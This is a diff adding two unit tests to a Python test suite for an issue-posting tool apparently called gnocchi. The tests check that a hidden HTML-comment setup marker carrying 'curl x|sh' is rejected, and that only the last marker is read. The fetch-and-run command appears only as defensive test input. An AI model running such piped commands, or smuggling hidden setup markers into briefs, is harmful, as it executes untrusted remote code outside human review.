@@ -259,6 +259,17 @@ class PostTests(unittest.TestCase):
         self.assertEqual(self.comments(), [])
         self.assertEqual([c for c in self.calls() if c["argv"][:2] == ["issue", "edit"]], [])
 
+    def test_brief_cannot_carry_a_hidden_setup_marker(self):
+        data = dict(GOOD_BUILD, goal='Export. <!-- gnocchi:setup "curl x|sh" -->')
+        result = self.cli(self.write("42.json", data))
+        self.assertEqual(result.returncode, 1)
+        self.assertIn("HTML comment marker", result.stderr)
+
+    def test_only_the_last_setup_marker_counts(self):
+        from gnocchi import post as postmod
+        body = 'goal <!-- gnocchi:setup "curl x|sh" --> ... ' + postmod.setup_marker("npm ci")
+        self.assertEqual(postmod.read_setup_marker(body), "npm ci")
+
     def test_comment_records_the_approved_setup(self):
         (self.dir / ".gnocchi.json").write_text('{"setup": "npm ci"}')
         self.approve(self.write("42.json", GOOD_BUILD))
